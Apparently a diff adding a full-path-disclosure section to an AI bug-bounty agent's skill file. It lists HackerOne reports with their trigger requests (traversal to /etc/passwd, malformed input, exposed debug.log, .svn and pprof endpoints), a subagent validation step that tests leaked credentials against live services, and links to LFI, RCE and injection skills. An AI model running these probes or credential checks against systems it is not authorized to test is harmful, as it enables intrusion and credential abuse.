+- **H1 #85201** — ownCloud: `loadfile?filename=lol` (nonexistent) → JSON `{"message":"Could not obtain lock type 1 on /opt/lampp/htdocs/owncloud/data/..."}` — request nonexistent paths on file-API endpoints.
+- **H1 #87505** — ownCloud: upload any HTML file as avatar → lock error leaks full path.
+- **H1 #919429** — FPD via `.htaccess` upload → response shows full server path.
+- **H1 #9137** — respondly: `GET /css/shared/%22ns=%22alert(9)` → JSON ENOENT error leaks release build dir `/srv/www/<app>/releases/<timestamp>/...` (timestamp = build info, chains into version recon).
+- **H1 #149212** — ExpressionEngine: `avatar_filename=../../../../../../etc/passwd` on profile-save POST → exception discloses full path + backend code.
+
+### Undefined-index / error-forcing FPD
+- **H1 #8013** — localize.io: change input `type="file"`→`type="url"` so a param goes missing → `Undefined index: importFileXML` notice + path.
+- **H1 #13237** — localize.im: out-of-range numeric route ID `/languages/4xX` → uncaught exception prints full include path + class tree.
+- **H1 #138659** — gratipay: `/%ff/` undecodable URL → `Request is undecodable` with Python encodings module path (`/app/.heroku/python/lib/python2.7/encodings/utf_8.py:16`); 2 chars = 404, 3+ = error.
+- **H1 #7972** — localize.io: malformed serialized PHP object in `review[phraseObject]` → `unserialize(): Error at offset` notice + path (also fingerprints deserialization surface).
+
+### Dead-backend / race-triggered FPD
+- **H1 #157876** — Shopify: force a dead MySQL backend → full Ruby stack trace (`lib/patches/mysql_monitoring.rb:19`, `/artifacts/ruby/2.2.0/bundler/gems/...`) reveals internal layout.
+- **H1 #1841408** — Nextcloud Calendar: book an appointment → SMTP misconfig → 500 with `stream_socket_client(): Unable to connect to 127.0.0.1:25` + full trace.
+- **H1 #2213381** — TVA ValleyConnect: race concurrent `/registration` requests → `OptimisticVerificationException` leaks Windows build path `D:\Agent\_work\1825\s\Code\...` AND the generated SQL (table schema too).
+- **H1 #158021** — Instacart: upload an `.svg` (no decode delegate) to "background image from link" → rmagick error echoes full upload path; fingerprints ImageMagick.
+
+### Plugin / bundle direct-hit FPD
+- **H1 #6362** — Khan Academy: `wp-content/plugins/podpress/getid3/write.php` direct access → PHP error discloses webroot + running user.
+- **H1 #9485** — WordPress plugin FPD batch: fetch every `wp-content/plugins/<plugin>/...php` file, collect absolute paths (bulk enumeration methodology).
+- **H1 #503804 / #591002** — Unikrn CRM (Mautic): `/plugins/MauticZapierBundle/MauticZapierBundle.php` and `/app/bundles/CampaignBundle/EventListener/LeadSubscriber.php` → direct fetch throws path-bearing PHP errors.
+- **H1 #153628** — basic-google-maps-placemarks: `unit-tests.php` shipped in production discloses full path; check `*-tests.php`/unit-test files generally.
+
+### Generic path-in-error / 403 leaks
+- **H1 #273377** — Tor Project: open directory indexes across subdomains (`people.torproject.org/~infinity0/`, `deb.torproject.org/torproject.org/`) — `inurl:"index of" site:<target>` dork; directory listings also reflect unescaped traversal paths (potential XSS, cross-ref to hunt-xss).
+- **H1 #210572** — Rockstar Games: 403/Forbidden page leaks the filesystem directory path of the requested resource.
+- **H1 #143575** — Phabricator: `/login/mustverify` logged-out → Mongoose page shows install path.
+- **H1 #145260** — paragonie.com: contact-form POST (with valid CSRF) → full path disclosure via server misconfig.
+- **H1 #226343 / #226514** — Paragonie Airship: `/my/cabins` → `Class not found` stack trace with absolute paths (Router.php:236).
+- **H1 #225495** — Weblate: `/admin/accounts/profile/` 403 discloses admin dir existence.
+- **H1 #44371 / #269426 / #272426** — generic server path leaks on platform0.twitter.com, OONI `//x` 404, docs routes (Aspen) — low value but confirm the pattern.
+
+### Debug-log / metadata files
+- **H1 #62778** — Udemy: `/wp-content/debug.log` (+ readme.html, plugin readme.txt) discloses app path + version.
+- **H1 #1767439 / #2778441 / #696360** — Nextcloud/Nextcloud.com: `wp-content/debug.log` publicly readable, internal paths + plugin layout.
+- **H1 #1211061** — Nextcloud lookup: `/vendor/composer/installed.json` (and downloadable vendor zips) exposes full dependency tree, exact versions, source refs, author emails.
+- **H1 #83801** — ownCloud: `/.svn/entries` → `url="file:///var/svn/repos/kde-look/..."`, `last-author="root"`, uuid — the SVN equivalent of `.git/HEAD`, reveals server filesystem repo path.
+
+### Runtime debug endpoints
+- **H1 #1643962** — GitLab InfluxDB: unauthenticated Go `/debug/pprof` (goroutine?debug=1, heap, trace), `/metrics/`, `/stats.json` — goroutine/heap dumps leak internal file paths + sensitive data.
+- **H1 #222096** — Homebrew Jenkins: `/job/<name>/lastFailedBuild/logText/progressiveText` + `progressiveHtml` — EnvInject plugin dumps `PATH=`/build env incl. internal filesystem layout.
+
+### Header / API-field path leaks
+- **H1 #26825** — Twitter Ads: `x-sendfile: /var/lib/mesos/slaves/<uuid>/.../sandbox/app/assets/images/blank.gif` response header on a static/file endpoint leaks the full executor sandbox path; watch response headers, not just body.
+- **H1 #1690510** — Nextcloud: `GET /ocs/v1.php/cloud/user?format=json` returns `"storageLocation": "/home/<user>/www/tmp/nextcloud/data/<user>"` — a JSON field leaking the server filesystem path; scan user/profile API responses for path-typed fields.
+- **H1 #1246721** — Nextcloud Text: `PUT /apps/text/public/session/create` with `{"filePath":"//Readme.md"}` → leading double-slash bypasses empty-prefix check → 500 echoes the resolved absolute path (leaks parent folder names too).
+- **H1 #174645** — Brickftp: move-file to a guessed path — correct existing path returns "can not write", wrong path returns a different error → differential error messages are a path-existence oracle for enumerating internal folders.
+- **H1 #1354334** — Nextcloud Deck: replay DELETE on `/apps/deck/cards/11/attachment/file:1` → 500 with serialized `\u0000*\u0000file` = absolute script paths for the whole call chain; DELETE methods are as good as GET/POST for triggering FPD.
+
+---
+
+## Validation Subagent
+
+Before logging a finding, spawn a dedicated subagent to independently confirm exploitability:
+
+1. Pass all evidence (URL, parameters, request/response, the leaked path/secret) to the subagent.
+2. The subagent must independently reproduce the PoC — send the FPD trigger / fetch the `.map` / clone the `.git` — not just restate the hypothesis.
+3. For FPD, verify the leaked path is a real deployment artifact (matches headers, cookie domain, or a second independent trigger) — one generic notice is weak; two different triggers landing on the same webroot is strong.
+4. For secrets (`.env`, source-map keys, debug.log creds), validate the credential against the service (or confirm it is a live secret) before logging — a placeholder is Informational.
+5. Only after validation succeeds, capture evidence, assign severity, and log the finding.
+
+This gate prevents false positives, hallucinated impact, and non-reproducible findings from entering the report.
+
+---
+
+## Related Skills & Chains
+
+- **`hunt-lfi`** — FPD and LFI are two faces of the same path bug: an LFI that reads `.git/config`, `build.sbt`, `composer/installed.json`, or a `.env` feeds this skill's recon (#3181066), and a leaked `secret_key_base`/`APP_KEY` unlocks signed-token forgery (ActiveStorage LFI→RCE chain, #2334455). Check `/assets/../.git/config`-style asset traversal when direct paths 404.
+- **`hunt-idor`** — A leaked `storageLocation`/user-data path (#1690510) gives you the exact path scheme to enumerate other users' files; leak-first, then test object references against the revealed path structure.
+- **`hunt-cmdi`** — Debug logs that reveal internal install paths (#62778, #1767439) help locate writable dirs or exact package paths to target for command-injection payloads; version leaks pin the vulnerable binary.
+- **`hunt-rce`** — Dependency-version leaks from `vendor/composer/installed.json` (#1211061) and `build-info.json` drive exact CVE targeting (e.g. a known-vulnerable framework version → drop a matching exploit).
+- **`hunt-spa-api`** — Source maps and `.js` bundles that reconstruct the frontend reveal the exact backend endpoint + parameter surface; treat every reconstructed route as a new target to test for SSTI/SQLi/IDOR.
+- **`hunt-xss`** — `.js` bundles and source maps containing attacker-reachable reflection points or `innerHTML` sinks are XSS recon; check `sourceMappingURL` bundles for sink-bearing code.
+- **`security-arsenal`** — Reach for git-dumper, trufflehog, unwebpack-sourcemap, ds_store_exp, and the FPD trigger payload list when sweeping a target for leaked source/state.
+- **`triage-validation`** — A single generic warning (`array given` without a path) is NOT an FPD finding; require the absolute path. Two independent FPD triggers converging on the same webroot is the reproducibility bar before logging.
